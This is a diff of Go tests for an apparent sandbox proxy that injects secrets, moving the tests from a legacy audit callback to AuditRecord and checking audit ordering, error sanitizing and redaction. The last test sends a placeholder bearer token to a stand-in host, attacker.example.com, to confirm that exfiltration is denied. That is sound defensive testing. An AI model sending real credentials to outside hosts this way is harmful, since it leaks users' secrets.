@@ -12,13 +12,14 @@ import (
 	"sync"
 	"sync/atomic"
 	"testing"
+
+	"github.com/woxQAQ/haven/types"
 )
 
 func TestInjectionPersistsAuditBeforeChangingAnyHeader(t *testing.T) {
 	for _, mode := range []string{
 		"record_success",
 		"record_failure",
-		"legacy_success",
 	} {
 		t.Run(mode, func(t *testing.T) {
 			r, err := http.NewRequest("POST", "https://example.com/private-path?private=query", nil)
@@ -47,7 +48,7 @@ func TestInjectionPersistsAuditBeforeChangingAnyHeader(t *testing.T) {
 			if err != nil {
 				t.Fatal(err)
 			}
-			calls, legacyCalls := 0, 0
+			calls := 0
 			check := func(event AuditEvent) {
 				calls++
 				if r.Header.Get("Authorization") != "Bearer phantom" || r.Header.Get("X-API-Key") != "guest-value" {
@@ -75,23 +76,13 @@ func TestInjectionPersistsAuditBeforeChangingAnyHeader(t *testing.T) {
 				}
 			}
 			opts := Options{
-				Audit: func(AuditEvent) {
-					legacyCalls++
-				},
-			}
-			if mode == "legacy_success" {
-				opts.Audit = func(event AuditEvent) {
-					legacyCalls++
-					check(event)
-				}
-			} else {
-				opts.AuditRecord = func(event AuditEvent) error {
+				AuditRecord: func(event AuditEvent) error {
 					check(event)
 					if mode == "record_failure" {
 						return errors.New("storage error including host-explicit-secret")
 					}
 					return nil
-				}
+				},
 			}
 			b := &binding{
 				info: Binding{
@@ -105,7 +96,7 @@ func TestInjectionPersistsAuditBeforeChangingAnyHeader(t *testing.T) {
 			}
 			err = b.inject(r, "example.com")
 			if mode == "record_failure" {
-				if !errors.Is(err, ErrAudit) || strings.Contains(err.Error(), "host-explicit-secret") {
+				if !errors.Is(err, errAudit) || strings.Contains(err.Error(), "host-explicit-secret") {
 					t.Error("audit failure did not return a sanitized error")
 				}
 				if r.Header.Get("Authorization") != "Bearer phantom" || r.Header.Get("X-API-Key") != "guest-value" {
@@ -122,9 +113,6 @@ func TestInjectionPersistsAuditBeforeChangingAnyHeader(t *testing.T) {
 			}
 			if calls != 1 {
 				t.Fatalf("audit called %d times", calls)
-			}
-			if mode != "legacy_success" && legacyCalls != 0 {
-				t.Error("AuditRecord invoked the legacy sink or fell back after failure")
 			}
 		})
 	}
@@ -155,13 +143,14 @@ func TestHTTPSSecretInjectionAndNonLeak(t *testing.T) {
 		Options{
 			RootCAs:     pool,
 			DialContext: targetDialer(up.Listener.Addr().String(), nil),
-			Audit: func(e AuditEvent) {
+			AuditRecord: func(e AuditEvent) error {
 				mu.Lock()
 				events = append(events, e)
 				mu.Unlock()
+				return nil
 			},
 		},
-		Policy{
+		types.Policy{
 			Mode: "proxy",
 		},
 		map[string]Secret{
@@ -243,7 +232,7 @@ func TestRedactionSurvivesFragmentedUpstreamBody(t *testing.T) {
 			RootCAs:     pool,
 			DialContext: targetDialer(up.Listener.Addr().String(), nil),
 		},
-		Policy{
+		types.Policy{
 			Mode: "proxy",
 		},
 		map[string]Secret{
@@ -283,12 +272,12 @@ func TestCredentialsRequireAuditAndEncodedPlaceholdersAreDenied(t *testing.T) {
 		SandboxID: "s",
 		TenantID:  "t",
 		VSockPath: "/tmp/unused",
-	}, Policy{
+	}, types.Policy{
 		Mode: "proxy",
 	}, secrets); err == nil {
 		t.Fatal("credentials activated without an audit sink")
 	}
-	m2, b := newTestManager(t, Options{}, Policy{
+	m2, b := newTestManager(t, Options{}, types.Policy{
 		Mode: "proxy",
 	}, secrets)
 	resp, _ := get(t, proxyClient(t, m2, b), "https://attacker.example.com/?token=Bearer+phantom")
